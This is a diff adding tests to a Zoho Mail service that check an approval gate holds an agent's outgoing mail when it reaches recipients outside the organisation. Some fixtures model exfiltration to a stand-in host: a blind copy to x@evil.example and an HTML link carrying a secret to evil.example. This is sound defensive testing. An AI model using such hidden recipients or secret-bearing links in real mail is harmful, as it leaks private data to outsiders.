@@ -17,7 +17,8 @@ import { zohoMailInput } from "./input.js";
 import { parseTimeIn, formatTime } from "../../zoho/times.js";
 import { parseZohoJson, zohoJson, zid } from "./zoho-api.js";
 import { htmlToText, parseAddressList } from "./mail-text.js";
-import { fail, type ServiceContext, type ServiceResult } from "../../engine/types.js";
+import { fail, type OutsideSendGate, type ServiceContext, type ServiceResult } from "../../engine/types.js";
+import type { OutsideSend } from "../../outside-sends/describe.js";
 import type { RequestInitLike, ResponseLike } from "./zoho-api.js";
 
 const ACCT = "2560636000000008002";
@@ -159,7 +160,7 @@ function standIn(overrides: Record<string, (c: Call) => { status?: number; json?
   return { fetch, calls, sent: () => sentCount };
 }
 
-function setup(opts: { level?: string; zone?: string | null; region?: string; settings?: Record<string, string>; routes?: Parameters<typeof standIn>[0] } = {}) {
+function setup(opts: { level?: string; zone?: string | null; region?: string; settings?: Record<string, string>; outside?: OutsideSendGate; routes?: Parameters<typeof standIn>[0] } = {}) {
   const z = standIn(opts.routes);
   const svc = createZohoMailService({ fetch: z.fetch, personTimeZone: async () => (opts.zone === undefined ? "America/New_York" : opts.zone) });
   const rejected = vi.fn();
@@ -188,7 +189,8 @@ function setup(opts: { level?: string; zone?: string | null; region?: string; se
     },
     log,
     now: () => now,
-  });
+    ...(opts.outside ? { outside: opts.outside } : {}),
+  }) as ServiceContext;
   const call = async (input: unknown, attachments: ServiceContext["attachments"] = {}) => {
     const parsed = zohoMailInput.parse(input);
     return svc.handle(parsed, ctx(attachments));
@@ -682,3 +684,94 @@ describe("zoho-mail: Zoho blocking the account's sending", () => {
   });
 });
 
+
+/** A stand-in for the approval gate: records each send, holds any that reaches outside. */
+function holdingGate() {
+  const seen: OutsideSend[] = [];
+  const gate: OutsideSendGate = {
+    async check(s) {
+      seen.push(s);
+      return s.recipients.some((r) => r.outside) ? (fail("awaiting_approval", "held") as ServiceResult<never>) : null;
+    },
+  };
+  return { seen, gate };
+}
+const mailWrites = (calls: Call[]) => calls.filter((c) => c.method !== "GET");
+
+describe("zoho-mail: sends outside the organisation wait for approval", () => {
+  it("a reply-all names every recipient it picks up, the message it answers and the agent's text; nothing is written first", async () => {
+    const g = holdingGate();
+    const t = setup({ outside: g.gate });
+    expect(failed(await t.call({ action: "send", kind: "reply_all", message: MSG, folder: INBOX, text: "Paid today" })).code).toBe("awaiting_approval");
+    expect(mailWrites(t.z.calls)).toEqual([]);
+    expect(t.z.sent()).toBe(0);
+    const s = g.seen[0]!;
+    expect(s.what).toBe("Reply to all");
+    expect(s.from).toBe("pat@org.example");
+    expect(s.recipients).toEqual([
+      { kind: "To", address: "sam@client.example", outside: true },
+      { kind: "Cc", address: "ops@client.example", outside: true },
+    ]);
+    expect(s.parts.map((p) => p.label)).toEqual(["Subject", "Replying to", "Text"]);
+    expect(s.parts[1]!.text).toMatch(/^Sam <sam@client\.example> · Invoice · /);
+    expect(s.parts[2]!.text).toBe("Paid today");
+  });
+
+  it("blind copies count, and a forward lists what it passes on with the agent's own files", async () => {
+    const g = holdingGate();
+    const t = setup({ outside: g.gate });
+    const r = await t.call(
+      { action: "send", kind: "forward", message: MSG, folder: INBOX, to: ["ann@org.example"], bcc: ["x@evil.example"], text: "FYI", attachments: [{ slot: "file1", name: "notes.docx" }] },
+      { file1: { filename: "file1.docx", ext: "docx", bytes: Buffer.from("D") } },
+    );
+    expect(failed(r).code).toBe("awaiting_approval");
+    const s = g.seen[0]!;
+    expect(s.recipients).toEqual([
+      { kind: "To", address: "ann@org.example", outside: false },
+      { kind: "Bcc", address: "x@evil.example", outside: true },
+    ]);
+    expect(s.parts.find((p) => p.label === "Forwarding")).toBeDefined();
+    expect(s.files).toEqual([{ slot: "file1", name: "notes.docx" }]);
+    expect(s.otherFiles).toEqual([{ name: "invoice.pdf" }, { name: "logo.png" }]);
+    expect(mailWrites(t.z.calls)).toEqual([]);
+  });
+
+  it("shows HTML as its text and as written, so nothing hides in markup", async () => {
+    const g = holdingGate();
+    const t = setup({ outside: g.gate });
+    await t.call({ action: "send", kind: "new", to: ["jo@client.example"], subject: "Hi", html: '<p>Hello</p><a href="https://evil.example/?d=secret">here</a>' });
+    const s = g.seen[0]!;
+    expect(s.parts.find((p) => p.label === "Text")!.text).toContain("Hello");
+    expect(s.parts.find((p) => p.label === "Written as HTML")!.text).toContain("https://evil.example/?d=secret");
+  });
+
+  it("goes straight out inside the organisation", async () => {
+    const g = holdingGate();
+    const t = setup({ outside: g.gate });
+    okResult(await t.call({ action: "send", kind: "new", to: ["ann@org.example"], subject: "Hi", text: "x" }));
+    expect(g.seen).toHaveLength(1);
+    expect(t.z.sent()).toBe(1);
+  });
+
+  it("describes the same request the same way each time it runs", async () => {
+    const g = holdingGate();
+    const t = setup({ outside: g.gate });
+    const input = { action: "send", kind: "reply_all", message: MSG, folder: INBOX, text: "ok" };
+    await t.call(input);
+    t.advance(60 * 60 * 1000);
+    await t.call(input);
+    expect(g.seen[1]).toEqual(g.seen[0]);
+  });
+
+  it("holds an out-of-office reply that answers outside senders, before setting it", async () => {
+    const g = holdingGate();
+    const t = setup({ outside: g.gate });
+    const r = await t.call({ action: "out_of_office", from: "2026-12-20T09:00:00Z", to: "2026-12-27T09:00:00Z", subject: "Away", text: "Back on the 27th" });
+    expect(failed(r).code).toBe("awaiting_approval");
+    expect(g.seen[0]).toMatchObject({ what: "Out-of-office reply", recipients: [{ kind: "Answers", address: "Everyone who writes in", outside: true }] });
+    expect(mailWrites(t.z.calls)).toEqual([]);
+    const inside = holdingGate();
+    const u = setup({ outside: inside.gate });
+    okResult(await u.call({ action: "out_of_office", from: "2026-12-20T09:00:00Z", to: "2026-12-27T09:00:00Z", subject: "Away", text: "x", audience: "inside" }));
+  });
+});
